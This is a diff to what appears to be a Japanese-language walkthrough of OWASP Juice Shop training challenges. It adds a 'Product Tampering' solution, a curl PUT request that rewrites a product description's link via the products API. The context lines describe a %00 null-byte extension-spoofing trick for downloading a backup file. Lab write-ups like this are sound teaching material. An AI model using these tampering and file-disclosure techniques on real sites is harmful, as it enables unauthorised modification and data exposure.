@@ -406,3 +406,21 @@ package.json.bakが確認できるが、11.Forgotten Sales Backupで使用した
 .mdとすることで拡張子を偽装するが、実際は％00で終了していると判定を受けるので、package.json.bakがダウンロードできる  
 達成
 
+### 23.Product Tampering
+商品一覧にあるOWASP SSL Advanced Forensic Tool (O-Saft)の商品説明欄のMore...のhrefをhttp://kimminich.deに変更する  
+18.XSS Tier 3を応用する  
+```
+curl -X PUT "https://[juice shop path]/api/Products/9" -H "Content-Type: application/json" --data-binary '{"description":"O-Saft is an easy to use tool to show information about SSL certificate and tests the SSL connection according given list of ciphers and various SSL configurations. <a href=¥"http://kimminich.de¥" target=¥"_blank¥">More...</a>"}'
+```
+上記で達成
+
+### 24.Vulnerable Library
+
+
+### 25.Easter Egg Tier 1
+
+
+### 26.Eye Candy
+
+
+### 27.Upload Size
